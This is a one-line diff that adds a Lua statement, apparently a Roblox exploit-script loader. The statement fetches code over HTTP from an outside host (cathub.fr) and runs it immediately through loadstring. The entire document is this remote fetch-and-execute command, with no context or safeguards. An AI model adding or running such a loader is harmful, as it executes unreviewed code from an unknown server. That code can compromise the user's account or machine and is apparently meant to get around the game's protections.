@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://cathub.fr/load/64a1f7244db8e67a4000cfeeadbc1d6a"))()
